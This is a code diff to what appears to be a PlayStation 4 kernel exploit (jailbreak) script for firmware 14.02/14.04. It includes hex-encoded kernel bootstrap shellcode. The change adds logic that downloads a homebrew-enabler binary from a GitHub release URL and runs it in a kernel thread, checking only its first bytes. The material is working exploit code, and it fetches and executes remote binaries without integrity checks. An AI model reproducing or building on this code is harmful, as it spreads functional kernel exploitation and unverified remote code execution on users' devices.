@@ -61,6 +61,22 @@ const TUNE = {
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
 
+const HEN_URL = "https://github.com/ItsJokerZz/nexHEN/releases/download/v1.05/nexHEN-PS4.bin";
+let HEN_CACHE = null;   // { src, bytes } -- fetched once per boot, reused across retries
+
+async function getHen(url, tag) {
+  if (HEN_CACHE) return HEN_CACHE;
+  const b = await fetchBytes(url, tag);
+  if (b && b.length) HEN_CACHE = { src: url, bytes: b };
+  return HEN_CACHE;
+}
+
+function isFlatPayload(b) {
+  if (!b || !b.length) return false;
+  if (b[0] === 0xe9) return true;
+  return b.length > 4 && b[0] === 0x55 && b[1] === 0x48 && b[2] === 0x89 && b[3] === 0xe5;
+}
+
 const BOOTSTRAP_1402 =
     "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
   + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
@@ -997,25 +1013,27 @@ async function attempt(ctx, opts) {
     return false;
   }
   
-  const henBin = is1404 ? "hen1404.bin" : "hen1402_184.bin";
-  let preflightHen = await fetchBytes(henBin, "preflight");
-  if (is1404 && (!preflightHen || !preflightHen.length)) {
-    say("[preflight] hen1404.bin not found, falling back to hen1402_184.bin on 14.04 hw");
-    preflightHen = await fetchBytes("hen1402_184.bin", "preflight");
+  const localHen = is1404 ? "hen1404.bin" : "hen1402_184.bin";
+  let hen = await getHen(HEN_URL, "preflight");
+  if (!hen) {
+    say("[preflight] nexHEN-PS4.bin unreachable, falling back to local " + localHen);
+    hen = await getHen(localHen, "preflight");
   }
-  if (!preflightHen || !preflightHen.length) {
-    say("[preflight] HEN bin missing (tried " + henBin + "); no kernel operations performed");
+  if (!hen) {
+    say("[preflight] no HEN payload (tried " + HEN_URL + " and " + localHen + "); no kernel operations performed");
     return false;
   }
-  if (!is1404 && preflightHen.length !== 764096) {
+  const henSrc = hen.src;
+  const preflightHen = hen.bytes;
+  if (henSrc === localHen && !is1404 && preflightHen.length !== 764096) {
     say("[preflight] hen1402_184.bin wrong size " + preflightHen.length + " (expected 764096); no kernel operations performed");
     return false;
   }
-  if (preflightHen[0] !== 0xE9) {
-    say("[preflight] HEN bin does not start with jmp (0xE9); not a raw payload, refusing");
+  if (!isFlatPayload(preflightHen)) {
+    say("[preflight] HEN bin is neither jmp (0xE9) nor flat PIC (55 48 89 E5); not a payload, refusing");
     return false;
   }
-  say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin + ")");
+  say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henSrc + ")");
 
   const missing = seedStubs();
   if (missing.length) {
@@ -1716,13 +1734,12 @@ async function attempt(ctx, opts) {
   
 
   
-  const payloadFile = is1404 ? "hen1404.bin" : "hen1402_184.bin";
-  say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw " + (is1404 ? "14.04" : "14.02"));
+  say("[p] Attempting HEN payload (" + henSrc + ") for fw " + (is1404 ? "14.04" : "14.02"));
   try {
-    iface.payload = await loadPayload(payloadFile);
-    if (is1404 && !iface.payload) {
-      say("[p] hen1404.bin load failed, retrying with hen1402_184.bin on 14.04 hw");
-      iface.payload = await loadPayload("hen1402_184.bin");
+    iface.payload = await loadPayload(henSrc, preflightHen);
+    if (!iface.payload && henSrc === HEN_URL) {
+      say("[p] nexHEN load failed, retrying with local " + localHen);
+      iface.payload = await loadPayload(localHen);
     }
   } catch (e) {
     say("[p] Error starting HEN thread: " + (e && e.message));
@@ -1763,8 +1780,8 @@ async function loadPayload(url, vorab) {
     say("[p] hen1402_184.bin wrong length " + blob.length + " (expected 764096), stopping");
     return false;
   }
-  if (blob[0] !== 0xe9) {
-    say("[p] " + url + " does not start with a jmp -- not a raw payload, refusing");
+  if (!isFlatPayload(blob)) {
+    say("[p] " + url + " is neither a jmp payload nor a flat PIC binary, refusing");
     return false;
   }
 
